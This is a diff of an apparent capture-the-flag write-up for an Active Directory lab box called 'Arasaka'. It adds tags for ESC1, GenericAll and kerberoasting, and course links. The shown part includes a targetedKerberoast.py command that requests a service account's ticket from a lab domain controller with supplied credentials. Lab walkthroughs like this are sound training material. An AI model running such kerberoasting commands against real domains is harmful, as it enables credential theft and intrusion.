@@ -1,4 +1,15 @@
+---
+description: A cool Active Directory Box
+tags:
+  - esc-1
+  - generic-all
+  - kerberoasting
+  - active-directory
+---
+
 # Arasaka
+
+{% embed url="https://www.hacksmarter.org/courses/f618f837-3060-40a3-81cf-31beeaadf37a" %}
 
 ## **Scenario**
 
@@ -596,7 +607,7 @@ INFO: Done in 01M 01S
 
 * For this we could use bloodyad again but idk why it didn’t work for me so i have done targetedKerberoast
 
-[https://github.com/ShutdownRepo/targetedKerberoast](https://github.com/ShutdownRepo/targetedKerberoast)
+{% embed url="https://github.com/ShutdownRepo/targetedKerberoast" %}
 
 ```
 python3 targetedKerberoast.py -d hacksmarter.local -u yorinobu -p password --request-user soulkiller.svc -f john --dc-ip 10.0.20.73
